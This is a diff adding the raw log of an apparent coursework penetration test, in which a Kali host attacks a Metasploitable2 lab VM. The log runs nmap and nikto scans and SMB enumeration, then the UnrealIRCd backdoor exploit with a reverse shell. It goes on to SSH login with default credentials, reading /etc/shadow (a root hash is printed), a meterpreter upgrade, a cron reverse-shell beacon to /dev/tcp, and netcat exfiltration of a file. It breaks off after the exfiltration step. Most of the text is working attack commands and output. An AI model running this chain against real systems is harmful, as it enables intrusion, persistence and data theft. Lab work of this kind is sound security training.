@@ -1,0 +1,496 @@
+[rsh kali try 1 rc=124: Warning: Permanently added '[127.0.0.1]:2222' (ED25519) to the list of known hosts.]
+Warning: Permanently added '[127.0.0.1]:2222' (ED25519) to the list of known hosts.
+[sudo] password for kali: === 4.1 reconnaissance: nmap -sS -sV -p- ===
+Starting Nmap 7.991 ( https://nmap.org ) at 2026-12-26 06:13 -0500
+Nmap scan report for 192.168.175.135
+Host is up (0.00072s latency).
+Not shown: 65505 closed tcp ports (reset)
+PORT      STATE SERVICE     VERSION
+21/tcp    open  ftp         vsftpd 2.3.4
+22/tcp    open  ssh         OpenSSH 4.7p1 Debian 8ubuntu1 (protocol 2.0)
+23/tcp    open  telnet      Linux telnetd
+25/tcp    open  smtp        Postfix smtpd
+53/tcp    open  domain      ISC BIND 9.4.2
+80/tcp    open  http        Apache httpd 2.2.8 ((Ubuntu) DAV/2)
+111/tcp   open  rpcbind     2 (RPC #100000)
+139/tcp   open  netbios-ssn Samba smbd 3.X - 4.X (workgroup: WORKGROUP)
+445/tcp   open  netbios-ssn Samba smbd 3.X - 4.X (workgroup: WORKGROUP)
+512/tcp   open  exec        netkit-rsh rexecd
+513/tcp   open  login
+514/tcp   open  tcpwrapped
+1099/tcp  open  java-rmi    GNU Classpath grmiregistry
+1524/tcp  open  bindshell   Metasploitable root shell
+2049/tcp  open  nfs         2-4 (RPC #100003)
+2121/tcp  open  ftp         ProFTPD 1.3.1
+3306/tcp  open  mysql       MySQL 5.0.51a-3ubuntu5
+3632/tcp  open  distccd     distccd v1 ((GNU) 4.2.4 (Ubuntu 4.2.4-1ubuntu4))
+5432/tcp  open  postgresql  PostgreSQL DB 8.3.0 - 8.3.7
+5900/tcp  open  vnc         VNC (protocol 3.3)
+6000/tcp  open  X11         (access denied)
+6667/tcp  open  irc         UnrealIRCd
+6697/tcp  open  irc         UnrealIRCd
+8009/tcp  open  ajp13       Apache Jserv (Protocol v1.3)
+8180/tcp  open  http        Apache Tomcat/Coyote JSP engine 1.1
+8787/tcp  open  drb         Ruby DRb RMI (Ruby 1.8; path /usr/lib/ruby/1.8/drb)
+35124/tcp open  status      1 (RPC #100024)
+41251/tcp open  mountd      1-3 (RPC #100005)
+45242/tcp open  nlockmgr    1-4 (RPC #100021)
+58166/tcp open  java-rmi    GNU Classpath grmiregistry
+MAC Address: 08:00:27:98:BF:A2 (Oracle VirtualBox virtual NIC)
+Service Info: Hosts:  metasploitable.localdomain, irc.Metasploitable.LAN; OSs: Unix, Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 135.93 seconds
+=== 4.1b web probes ===
+http_root=200
+<html><head><title>Metasploitable2 - Linux</title></head><body>
+<pre>
+
+                _                  _       _ _        _     _      ____  
+ _ __ ___   ___| |_ __ _ ___ _ __ | | ___ (_) |_ __ _| |__ | | ___|___ \ 
+| '_ ` _ \ / _ \ __/ _` / __| '_ \| |/ _ \| | __/ _` | '_ \| |/ _ \ __) |
+| | | | | |  __/ || (_| \__ \ |_) | | (_) | | || (_| | |_) | |  __// __/ 
+|_| |_| |_|\___|\__\__,_|___/ .__/|_|\___/|_|\__\__,_|_.__/|_|\___|_____|
+phpMyAdmin=200
+dav=200
+=== 4.2 vulnerability scan: nikto ===
+- Nikto v2.6.1
+---------------------------------------------------------------------------
++ Target IP:          192.168.175.135
++ Target Hostname:    192.168.175.135
++ Target Port:        80
++ Platform:           Unknown
++ Start Time:         2026-12-26 06:15:56 (GMT-5)
+---------------------------------------------------------------------------
++ Server: Apache/2.2.8 (Ubuntu) DAV/2
++ [000287] /: Retrieved x-powered-by header: PHP/5.2.4-2ubuntu5.10.
++ [750500] /icons/: Directory indexing found. See: CWE-548
++ No CGI Directories found (use '-C all' to force check all possible dirs). CGI tests skipped.
++ [999967] /: Web Server returns a valid response with junk HTTP methods which may cause false positives.
++ [000434] /: HTTP TRACE method is active and replies which suggests the host is vulnerable to XST. See: https://owasp.org/www-community/attacks/Cross_Site_Tracing
++ [013587] /: Suggested security header missing: content-security-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/CSP
++ [013587] /: Suggested security header missing: strict-transport-security. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Strict-Transport-Security
++ [013587] /: Suggested security header missing: permissions-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Permissions-Policy
++ [013587] /: Suggested security header missing: x-content-type-options. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/X-Content-Type-Options
++ [013587] /: Suggested security header missing: referrer-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Referrer-Policy
++ [600050] Apache/2.2.8 appears to be outdated (current is at least 2.4.68).
++ [600625] PHP/5.2.4-2ubuntu5.10 appears to be outdated (current is at least 8.5.8).
++ [999100] /index: Uncommon header(s) 'tcn' found, with contents: list.
++ [999965] /index: Apache mod_negotiation is enabled with MultiViews, which allows attackers to easily brute force file names. The following alternatives for 'index' were found: index.php. See: https://exchange.xforce.ibmcloud.com/vulnerabilities/8275
++ [750510] /phpinfo.php: Output from the phpinfo() function was found.
++ [750500] /doc/: Directory indexing found. See: CWE-548
++ [001213] /doc/: The /doc/ directory is browsable. This may be /usr/doc. See: https://nvd.nist.gov/vuln/detail/CVE-1999-0678
++ [001384] /?=PHPB8B5F2A0-3C92-11d3-A3A9-4C7B08C10000: PHP Easter Eggs reveals potentially sensitive information via HTTP requests that contain specific QUERY strings. See: https://labs.detectify.com/writeups/do-you-dare-to-show-your-php-easter-egg/
++ [001385] /?=PHPE9568F36-D428-11d2-A769-00AA001ACF42: PHP Easter Egg reveals potentially sensitive information via HTTP requests that contain specific QUERY strings. See: https://labs.detectify.com/writeups/do-you-dare-to-show-your-php-easter-egg/
++ [001386] /?=PHPE9568F34-D428-11d2-A769-00AA001ACF42: PHP Easter Egg reveals potentially sensitive information via HTTP requests that contain specific QUERY strings. See: https://labs.detectify.com/writeups/do-you-dare-to-show-your-php-easter-egg/
++ [001387] /?=PHPE9568F35-D428-11d2-A769-00AA001ACF42: PHP Easter Egg reveals potentially sensitive information via HTTP requests that contain specific QUERY strings. See: https://labs.detectify.com/writeups/do-you-dare-to-show-your-php-easter-egg/
++ [001795] /phpMyAdmin/changelog.php: phpMyAdmin is for managing MySQL databases, and should be protected or limited to authorized hosts.
++ [999984] /phpMyAdmin/ChangeLog: Server may leak inodes via ETags, header found with file /phpMyAdmin/ChangeLog, inode: 92462, size: 40540, mtime: Tue Dec  9 12:24:00 2008. See: https://nvd.nist.gov/vuln/detail/CVE-2003-1418
++ [001796] /phpMyAdmin/ChangeLog: phpMyAdmin is for managing MySQL databases, and should be protected or limited to authorized hosts.
++ [750500] /test/: Directory indexing found. See: CWE-548
++ [001894] /test/: This might be interesting.
++ [002989] /phpinfo.php: PHP is installed, and a test script which runs phpinfo() was found. This gives a lot of system information. See: CWE-552
++ [003584] /icons/README: Apache default file found. See: https://www.vntweb.co.uk/apache-restricting-access-to-iconsreadme/
++ [006672] /phpMyAdmin/Documentation.html: phpMyAdmin is for managing MySQL databases, and should be protected or limited to authorized hosts.
++ [007107] /phpMyAdmin/README: phpMyAdmin is for managing MySQL databases, and should be protected or limited to authorized hosts. See: https://typo3.org/
++ [007342] /: X-Frame-Options header is deprecated and was replaced with the Content-Security-Policy HTTP header with the frame-ancestors directive. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/X-Frame-Options
++ [007352] /: The X-Content-Type-Options header is not set. This could allow the user agent to render the content of the site in a different fashion to the MIME type. See: https://www.netsparker.com/web-vulnerability-scanner/vulnerabilities/missing-content-type-header/
++ 8235 requests: 0 errors and 31 items reported on the remote host
++ End Time:           2026-12-26 06:16:26 (GMT-5) (30 seconds)
+---------------------------------------------------------------------------
++ 1 host(s) tested
+=== 4.2b metasploit auxiliary scanners and the rest of the chain ===
+=== kali firewall state before the run
+=== 4.4 enumeration in its own console, its own time limit ===
+[*] Processing /tmp/p4enum.rc for ERB directives.
+resource (/tmp/p4enum.rc)> setg RHOSTS 192.168.175.135
+RHOSTS => 192.168.175.135
+resource (/tmp/p4enum.rc)> setg THREADS 4
+THREADS => 4
+resource (/tmp/p4enum.rc)> echo === 4.4 users seen over SMB ===
+[*] exec: echo === 4.4 users seen over SMB ===
+
+=== 4.4 users seen over SMB ===
+resource (/tmp/p4enum.rc)> use auxiliary/scanner/smb/smb_enumusers
+[*] New in Metasploit 6.4 - This module can target a SESSION or an RHOST
+resource (/tmp/p4enum.rc)> run
+[-] 192.168.175.135:445 - SAMR connection failed: Msf::Exploit::Remote::MsSamr::MsSamrUnknownError The server responded with an unexpected status code: STATUS_OBJECT_NAME_NOT_FOUND
+[-] 192.168.175.135:445 - SAMR connection failed: Msf::Exploit::Remote::MsSamr::MsSamrUnknownError The server responded with an unexpected status code: STATUS_OBJECT_NAME_NOT_FOUND
+[*] 192.168.175.135: - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+resource (/tmp/p4enum.rc)> echo === 4.4 shares seen over SMB ===
+[*] exec: echo === 4.4 shares seen over SMB ===
+
+=== 4.4 shares seen over SMB ===
+resource (/tmp/p4enum.rc)> use auxiliary/scanner/smb/smb_enumshares
+[*] New in Metasploit 6.4 - This module can target a SESSION or an RHOST
+resource (/tmp/p4enum.rc)> run
+[*] 192.168.175.135:139 - Unix  (Unknown)
+[+] 192.168.175.135:139 - print$ - (DISK) Printer Drivers
+[+] 192.168.175.135:139 - tmp - (DISK) oh noes!
+[+] 192.168.175.135:139 - opt - (DISK) 
+[+] 192.168.175.135:139 - IPC$ - (IPC) IPC Service (metasploitable server (Samba 3.0.20-Debian))
+[+] 192.168.175.135:139 - ADMIN$ - (IPC) IPC Service (metasploitable server (Samba 3.0.20-Debian))
+[*] 192.168.175.135: - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+resource (/tmp/p4enum.rc)> echo === 4.4 services seen over TCP ===
+[*] exec: echo === 4.4 services seen over TCP ===
+
+=== 4.4 services seen over TCP ===
+resource (/tmp/p4enum.rc)> use auxiliary/scanner/portscan/tcp
+resource (/tmp/p4enum.rc)> set PORTS 21,22,23,25,80,139,445,3306,3632,5432,6667,9001
+PORTS => 21,22,23,25,80,139,445,3306,3632,5432,6667,9001
+resource (/tmp/p4enum.rc)> set TIMEOUT 10
+TIMEOUT => 10
+resource (/tmp/p4enum.rc)> run
+[+] 192.168.175.135       - 192.168.175.135:21 - TCP OPEN
+[+] 192.168.175.135       - 192.168.175.135:22 - TCP OPEN
+[+] 192.168.175.135       - 192.168.175.135:23 - TCP OPEN
+[+] 192.168.175.135       - 192.168.175.135:25 - TCP OPEN
+[+] 192.168.175.135       - 192.168.175.135:80 - TCP OPEN
+[+] 192.168.175.135       - 192.168.175.135:139 - TCP OPEN
+[+] 192.168.175.135       - 192.168.175.135:445 - TCP OPEN
+[+] 192.168.175.135       - 192.168.175.135:3306 - TCP OPEN
+[+] 192.168.175.135       - 192.168.175.135:3632 - TCP OPEN
+[+] 192.168.175.135       - 192.168.175.135:5432 - TCP OPEN
+[+] 192.168.175.135       - 192.168.175.135:6667 - TCP OPEN
+[*] 192.168.175.135       - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+resource (/tmp/p4enum.rc)> exit
+enum_rc=0
+=== 4.4 enumeration over the SSH foothold ===
+/tmp/part4-six.sh: line 120: sshpass: command not found
+BOUND_9001
+[*] Processing /tmp/p4.rc for ERB directives.
+resource (/tmp/p4.rc)> spool /tmp/p4-msf.log
+[*] Spooling to file /tmp/p4-msf.log...
+resource (/tmp/p4.rc)> setg RHOSTS 192.168.175.135
+RHOSTS => 192.168.175.135
+resource (/tmp/p4.rc)> setg LHOST 192.168.175.131
+LHOST => 192.168.175.131
+resource (/tmp/p4.rc)> setg LPORT 4444
+LPORT => 4444
+resource (/tmp/p4.rc)> setg ExitOnSession false
+ExitOnSession => false
+resource (/tmp/p4.rc)> echo === 4.2 auxiliary scanners ===
+[*] exec: echo === 4.2 auxiliary scanners ===
+
+=== 4.2 auxiliary scanners ===
+resource (/tmp/p4.rc)> use auxiliary/scanner/smb/smb_version
+resource (/tmp/p4.rc)> run
+[*] 192.168.175.135:445   - SMB Detected (versions: 1) (preferred dialect: ) (signatures: optional)
+[+] 192.168.175.135:445   -   Host is running Unix
+[*] 192.168.175.135:445   -   SMB signing is not required
+[*] 192.168.175.135       - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+resource (/tmp/p4.rc)> use auxiliary/scanner/ftp/ftp_version
+resource (/tmp/p4.rc)> run
+[+] 192.168.175.135:21    - FTP Banner: vsFTPd 2.3.4
+[*] 192.168.175.135:21    - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+resource (/tmp/p4.rc)> use auxiliary/scanner/ssh/ssh_version
+resource (/tmp/p4.rc)> run
+[*] 192.168.175.135 - could not settle on host_key algorithm, retrying with deprecated algorithms enabled
+[*] 192.168.175.135 - Key Fingerprint: ssh-rsa AAAAB3NzaC1yc2EAAAABIwAAAQEAstqnuFMBOZvO3WTEjP4TUdjgWkIVNdTq6kboEDjteOfc65TlI7sRvQBwqAhQjeeyyIk8T55gMDkOD0akSlSXvLDcmcdYfxeIF0ZSuT+nkRhij7XSSA/Oc5QSk3sJ/SInfb78e3anbRHpmkJcVgETJ5WhKObUNf1AKZW++4Xlc63M4KI5cjvMMIPEVOyR3AKmI78Fo3HJjYucg87JjLeC66I7+dlEYX6zT8i1XYwa/L1vZ3qSJISGVu8kRPikMv/cNSvki4j+qDYyZ2E5497W87+Ed46/8P42LNGoOV8OcX/ro6pAcbEPUdUEfkJrqi2YXbhvwIJ0gFMb6wfe5cnQew==
+[*] 192.168.175.135 - SSH server version: SSH-2.0-OpenSSH_4.7p1 Debian-8ubuntu1
+[*] 192.168.175.135 - Server Information and Encryption
+=================================
+
+  Type                     Value                                 Note
+  ----                     -----                                 ----
+  encryption.compression   none
+  encryption.compression   zlib@openssh.com
+  encryption.encryption    aes128-cbc                            Deprecated
+  encryption.encryption    3des-cbc                              Deprecated
+  encryption.encryption    blowfish-cbc                          Deprecated
+  encryption.encryption    cast128-cbc                           Deprecated
+  encryption.encryption    arcfour128                            Deprecated
+  encryption.encryption    arcfour256                            Deprecated
+  encryption.encryption    arcfour                               Deprecated
+  encryption.encryption    aes192-cbc                            Deprecated
+  encryption.encryption    aes256-cbc                            Deprecated
+  encryption.encryption    rijndael-cbc@lysator.liu.se           Deprecated
+  encryption.encryption    aes128-ctr
+  encryption.encryption    aes192-ctr
+  encryption.encryption    aes256-ctr
+  encryption.hmac          hmac-md5                              Deprecated
+  encryption.hmac          hmac-sha1
+  encryption.hmac          umac-64@openssh.com
+  encryption.hmac          hmac-ripemd160                        Deprecated
+  encryption.hmac          hmac-ripemd160@openssh.com
+  encryption.hmac          hmac-sha1-96                          Deprecated
+  encryption.hmac          hmac-md5-96                           Deprecated
+  encryption.host_key      ssh-rsa
+  encryption.host_key      ssh-dss
+  encryption.key_exchange  diffie-hellman-group-exchange-sha256
+  encryption.key_exchange  diffie-hellman-group-exchange-sha1    Deprecated
+  encryption.key_exchange  diffie-hellman-group14-sha1
+  encryption.key_exchange  diffie-hellman-group1-sha1            Deprecated
+  fingerprint_db           ssh.banner
+  openssh.comment          Debian-8ubuntu1
+  os.cpe23                 cpe:/o:canonical:ubuntu_linux:8.04
+  os.family                Linux
+  os.product               Linux
+  os.vendor                Ubuntu
+  os.version               8.04
+  service.cpe23            cpe:/a:openbsd:openssh:4.7p1
+  service.family           OpenSSH
+  service.product          OpenSSH
+  service.protocol         ssh
+  service.vendor           OpenBSD
+  service.version          4.7p1
+
+[*] Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+resource (/tmp/p4.rc)> sleep 3
+resource (/tmp/p4.rc)> echo === 4.3 initial exploitation unreal_ircd backdoor 6667 ===
+[*] exec: echo === 4.3 initial exploitation unreal_ircd backdoor 6667 ===
+
+=== 4.3 initial exploitation unreal_ircd backdoor 6667 ===
+resource (/tmp/p4.rc)> use exploit/unix/irc/unreal_ircd_3281_backdoor
+[*] Using configured payload cmd/linux/http/x86/meterpreter/reverse_tcp
+resource (/tmp/p4.rc)> set PAYLOAD cmd/unix/reverse
+PAYLOAD => cmd/unix/reverse
+resource (/tmp/p4.rc)> set RPORT 6667
+RPORT => 6667
+resource (/tmp/p4.rc)> run
+[*] Started reverse TCP double handler on 192.168.175.131:4444 
+[*] 192.168.175.135:6667 - Running automatic check ("set AutoCheck false" to disable)
+[*] 192.168.175.135:6667 - Connected to 192.168.175.135:6667
+[*] 192.168.175.135:6667 - Trying to register a new IRC user: elois
+[+] 192.168.175.135:6667 - The target appears to be vulnerable. UnrealIRCd detected after registration
+[*] 192.168.175.135:6667 - Connected to 192.168.175.135:6667
+[*] 192.168.175.135:6667 - Sending IRC backdoor command
+[*] Accepted the first client connection...
+[*] Accepted the second client connection...
+[*] Command: echo liGvhtJwBeWcG0eI;
+[*] Writing to socket A
+[*] Writing to socket B
+[*] Reading from sockets...
+[*] Reading from socket B
+[*] B: "liGvhtJwBeWcG0eI\r\n"
+[*] Matching...
+[*] A is input...
+[*] Command shell session 1 opened (192.168.175.131:4444 -> 192.168.175.135:39467) at 2026-12-26 06:17:29 -0500
+
+sh: line 7: kali: command not found
+[-] Session manipulation failed: SIGTERM ["/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:682:in `strip'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:682:in `shell_write'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:620:in `run_single'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:825:in `_interact_stream'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:801:in `block in _interact'", "/usr/share/metasploit-framework/lib/rex/ui/text/shell/history_manager.rb:37:in `with_context'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:800:in `_interact'", "/usr/share/metasploit-framework/lib/rex/ui/interactive.rb:53:in `interact'", "/usr/share/metasploit-framework/lib/msf/ui/console/command_dispatcher/core.rb:1763:in `cmd_sessions'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:582:in `run_command'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:531:in `block in run_single'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in `each'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in `run_single'", "/usr/share/metasploit-framework/lib/msf/ui/console/command_dispatcher/exploit.rb:194:in `cmd_exploit'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:582:in `run_command'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:531:in `block in run_single'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in `each'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in `run_single'", "/usr/share/metasploit-framework/lib/rex/ui/text/resource.rb:69:in `load_resource'", "/usr/share/metasploit-framework/lib/msf/ui/console/driver.rb:200:in `block in initialize'", "/usr/share/metasploit-framework/lib/msf/ui/console/driver.rb:199:in `each'", "/usr/share/metasploit-framework/lib/msf/ui/console/driver.rb:199:in `initialize'", "/usr/share/metasploit-framework/lib/metasploit/framework/command/console.rb:112:in `new'", "/usr/share/metasploit-framework/lib/metasploit/framework/command/console.rb:112:in `driver'", "/usr/share/metasploit-framework/lib/metasploit/framework/command/console.rb:56:in `start'", "/usr/share/metasploit-framework/lib/metasploit/framework/command/base.rb:82:in `start'", "/usr/bin/msfconsole:23:in `<main>'"]
+resource (/tmp/p4.rc)> sleep 25
+resource (/tmp/p4.rc)> sessions -l
+
+Active sessions
+===============
+
+  Id  Name  Type            Information  Connection
+  --  ----  ----            -----------  ----------
+  1         shell cmd/unix               192.168.175.131:4444 -> 192.168.175.135:39467 (192.168.175.135)
+
+resource (/tmp/p4.rc)> echo === 4.4 enumeration: own console, see 4.4 block below ===
+[*] exec: echo === 4.4 enumeration: own console, see 4.4 block below ===
+
+=== 4.4 enumeration: own console, see 4.4 block below ===
+resource (/tmp/p4.rc)> echo === 4.4 privilege escalation: reuse the account the enumeration exposed ===
+[*] exec: echo === 4.4 privilege escalation: reuse the account the enumeration exposed ===
+
+=== 4.4 privilege escalation: reuse the account the enumeration exposed ===
+resource (/tmp/p4.rc)> use auxiliary/scanner/ssh/ssh_login
+resource (/tmp/p4.rc)> set USERNAME msfadmin
+USERNAME => msfadmin
+resource (/tmp/p4.rc)> set PASSWORD msfadmin
+PASSWORD => msfadmin
+resource (/tmp/p4.rc)> set STOP_ON_SUCCESS true
+STOP_ON_SUCCESS => true
+resource (/tmp/p4.rc)> set CreateSession true
+CreateSession => true
+resource (/tmp/p4.rc)> run
+[*] 192.168.175.135:22    - Starting bruteforce
+[*] 192.168.175.135:22 SSH - Testing User/Pass combinations
+[+] 192.168.175.135:22    - Success: 'msfadmin:msfadmin' 'uid=1000(msfadmin) gid=1000(msfadmin) groups=4(adm),20(dialout),24(cdrom),25(floppy),29(audio),30(dip),44(video),46(plugdev),107(fuse),111(lpadmin),112(admin),119(sambashare),1000(msfadmin) Linux metasploitable 2.6.24-16-server #1 SMP Thu Apr 10 13:58:00 UTC 2008 i686 GNU/Linux '
+[*] SSH session 2 opened (192.168.175.131:43569 -> 192.168.175.135:22) at 2026-12-26 06:42:07 -0500
+[*] Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+resource (/tmp/p4.rc)> sleep 10
+resource (/tmp/p4.rc)> sessions -l
+
+Active sessions
+===============
+
+  Id  Name  Type            Information                        Connection
+  --  ----  ----            -----------                        ----------
+  1         shell cmd/unix                                     192.168.175.131:4444 -> 192.168.175.135:39467 (192.168.175.135)
+  2         shell linux     SSH msfadmin @ 192.168.175.135:22  192.168.175.131:43569 -> 192.168.175.135:22 (192.168.175.135)
+
+resource (/tmp/p4.rc)> sessions -i 2 -c "id"
+[*] Running 'id' on shell session 2 (192.168.175.135)
+uid=1000(msfadmin) gid=1000(msfadmin) groups=4(adm),20(dialout),24(cdrom),25(floppy),29(audio),30(dip),44(video),46(plugdev),107(fuse),111(lpadmin),112(admin),119(sambashare),1000(msfadmin)
+
+resource (/tmp/p4.rc)> sessions -i 2 -c "echo msfadmin | sudo -S -l 2>&1 | tail -6"
+[*] Running 'echo msfadmin | sudo -S -l 2>&1 | tail -6' on shell session 2 (192.168.175.135)
+[sudo] password for msfadmin: 
+User msfadmin may run the following commands on this host:
+    (ALL) ALL
+
+resource (/tmp/p4.rc)> sessions -i 2 -c "echo msfadmin | sudo -S -i id 2>&1 | tail -2"
+[*] Running 'echo msfadmin | sudo -S -i id 2>&1 | tail -2' on shell session 2 (192.168.175.135)
+stdin: is not a tty
+/usr/bin/id: /usr/bin/id: cannot execute binary file
+
+resource (/tmp/p4.rc)> sessions -i 2 -c "echo msfadmin | sudo -S head -3 /etc/shadow 2>&1"
+[*] Running 'echo msfadmin | sudo -S head -3 /etc/shadow 2>&1' on shell session 2 (192.168.175.135)
+root:$1$/avpfBJ1$x0z8w5UF9Iv./DR9E9Lid.:14747:0:99999:7:::
+daemon:*:14684:0:99999:7:::
+bin:*:14684:0:99999:7:::
+
+resource (/tmp/p4.rc)> echo === 4.5 C2: upgrade the root session to meterpreter ===
+[*] exec: echo === 4.5 C2: upgrade the root session to meterpreter ===
+
+=== 4.5 C2: upgrade the root session to meterpreter ===
+resource (/tmp/p4.rc)> sessions -u 2
+[*] Executing 'post/multi/manage/shell_to_meterpreter' on session: [2]
+[*] Upgrading session ID: 2
+[*] Starting exploit/multi/handler
+[*] Started reverse TCP handler on 192.168.175.131:4444 
+[*] Sending stage (1079144 bytes) to 192.168.175.135
+[*] Meterpreter session 3 opened (192.168.175.131:4444 -> 192.168.175.135:59381) at 2026-12-26 06:43:07 -0500
+[*] Command stager progress: 100.00% (773/773 bytes)
+resource (/tmp/p4.rc)> sleep 50
+resource (/tmp/p4.rc)> sessions -l
+
+Active sessions
+===============
+
+  Id  Name  Type                   Information                            Connection
+  --  ----  ----                   -----------                            ----------
+  1         shell cmd/unix                                                192.168.175.131:4444 -> 192.168.175.135:39467 (192.168.175.135)
+  2         shell linux            SSH msfadmin @ 192.168.175.135:22      192.168.175.131:43569 -> 192.168.175.135:22 (192.168.175.135)
+  3         meterpreter x86/linux  msfadmin @ metasploitable.localdomain  192.168.175.131:4444 -> 192.168.175.135:59381 (192.168.175.135)
+
+resource (/tmp/p4.rc)> sessions -i 3 -c "getuid; sysinfo" 2>/dev/null || sessions -i 4 -c "getuid; sysinfo"
+[-] Invalid session identifier: 4
+[-] Invalid session identifier: 4
+resource (/tmp/p4.rc)> echo === 4.5 persistence: the listener first ===
+[*] exec: echo === 4.5 persistence: the listener first ===
+
+=== 4.5 persistence: the listener first ===
+resource (/tmp/p4.rc)> use exploit/multi/handler
+[*] Using configured payload generic/shell_reverse_tcp
+resource (/tmp/p4.rc)> set PAYLOAD cmd/unix/reverse_bash
+PAYLOAD => cmd/unix/reverse_bash
+resource (/tmp/p4.rc)> set LPORT 4445
+LPORT => 4445
+resource (/tmp/p4.rc)> set ExitOnSession false
+ExitOnSession => false
+resource (/tmp/p4.rc)> exploit -j
+[*] Exploit running as background job 1.
+[*] Exploit completed, but no session was created.
+resource (/tmp/p4.rc)> sleep 8
+[*] Started reverse TCP handler on 192.168.175.131:4445 
+resource (/tmp/p4.rc)> jobs -l
+
+Jobs
+====
+
+  Id  Name                    Payload                Payload opts
+  --  ----                    -------                ------------
+  1   Exploit: multi/handler  cmd/unix/reverse_bash  tcp://192.168.175.131:4445
+
+resource (/tmp/p4.rc)> echo === 4.5 cron running and no firewall in the way, on the target ===
+[*] exec: echo === 4.5 cron running and no firewall in the way, on the target ===
+
+=== 4.5 cron running and no firewall in the way, on the target ===
+resource (/tmp/p4.rc)> sessions -i 2 -c "/etc/init.d/cron start; sleep 2; ps aux | grep [c]ron | head -3; echo ---iptables; iptables -L -n 2>/dev/null | head -8; echo ---crontab-before; crontab -l 2>/dev/null"
+[*] Running '/etc/init.d/cron start; sleep 2; ps aux | grep [c]ron | head -3; echo ---iptables; iptables -L -n 2>/dev/null | head -8; echo ---crontab-before; crontab -l 2>/dev/null' on shell session 2 (192.168.175.135)
+ * Starting periodic command scheduler crond
+   ...fail!
+root      4514  0.0  0.0   2104   896 ?        Ss   04:38   0:00 /usr/sbin/cron
+---iptables
+---crontab-before
+
+resource (/tmp/p4.rc)> echo === 4.5 install the beacon ===
+[*] exec: echo === 4.5 install the beacon ===
+
+=== 4.5 install the beacon ===
+resource (/tmp/p4.rc)> sessions -i 2 -c "(crontab -l 2>/dev/null | grep -v 4445; echo '* * * * * /bin/bash -c \"bash -i >& /dev/tcp/192.168.175.131/4445 0>&1\"') | crontab -; echo ---installed; crontab -l"
+[*] Running '(crontab -l 2>/dev/null | grep -v 4445; echo '* * * * * /bin/bash -c "bash -i >& /dev/tcp/192.168.175.131/4445 0>&1"') | crontab -; echo ---installed; crontab -l' on shell session 2 (192.168.175.135)
+---installed
+* * * * * /bin/bash -c "bash -i >& /dev/tcp/192.168.175.131/4445 0>&1"
+
+resource (/tmp/p4.rc)> echo === 4.5 wait for the beacon to call back by itself ===
+[*] exec: echo === 4.5 wait for the beacon to call back by itself ===
+
+=== 4.5 wait for the beacon to call back by itself ===
+resource (/tmp/p4.rc)> sleep 200
+resource (/tmp/p4.rc)> sessions -l
+
+Active sessions
+===============
+
+  Id  Name  Type                   Information                            Connection
+  --  ----  ----                   -----------                            ----------
+  1         shell cmd/unix                                                192.168.175.131:4444 -> 192.168.175.135:39467 (192.168.175.135)
+  2         shell linux            SSH msfadmin @ 192.168.175.135:22      192.168.175.131:43569 -> 192.168.175.135:22 (192.168.175.135)
+  3         meterpreter x86/linux  msfadmin @ metasploitable.localdomain  192.168.175.131:4444 -> 192.168.175.135:59381 (192.168.175.135)
+
+resource (/tmp/p4.rc)> echo === 4.6 exfiltration: dummy file on the target ===
+[*] exec: echo === 4.6 exfiltration: dummy file on the target ===
+
+=== 4.6 exfiltration: dummy file on the target ===
+resource (/tmp/p4.rc)> sessions -i 2 -c "echo CNE417_EXFIL_$(date -u +%Y%m%dT%H%M%SZ) > /tmp/cne417-exfil.txt; cat /tmp/cne417-exfil.txt; sha256sum /tmp/cne417-exfil.txt; ls -l /tmp/cne417-exfil.txt"
+[*] Running 'echo CNE417_EXFIL_$(date -u +%Y%m%dT%H%M%SZ) > /tmp/cne417-exfil.txt; cat /tmp/cne417-exfil.txt; sha256sum /tmp/cne417-exfil.txt; ls -l /tmp/cne417-exfil.txt' on shell session 2 (192.168.175.135)
+CNE417_EXFIL_20261226T114755Z
+003d3eb0dc5d1ee09ad245eeed69000cdf27f3ab780f7bdf7ddb35ff3edb7aec  /tmp/cne417-exfil.txt
+-rw-r--r-- 1 msfadmin msfadmin 30 2026-12-26 06:47 /tmp/cne417-exfil.txt
+
+resource (/tmp/p4.rc)> echo === 4.6 the same file over netcat to 9001 ===
+[*] exec: echo === 4.6 the same file over netcat to 9001 ===
+
+=== 4.6 the same file over netcat to 9001 ===
+resource (/tmp/p4.rc)> sessions -i 2 -c "nc 192.168.175.131 9001 < /tmp/cne417-exfil.txt; echo exfil_rc=$?"
+[*] Running 'nc 192.168.175.131 9001 < /tmp/cne417-exfil.txt; echo exfil_rc=$?' on shell session 2 (192.168.175.135)
+
+resource (/tmp/p4.rc)> sleep 12
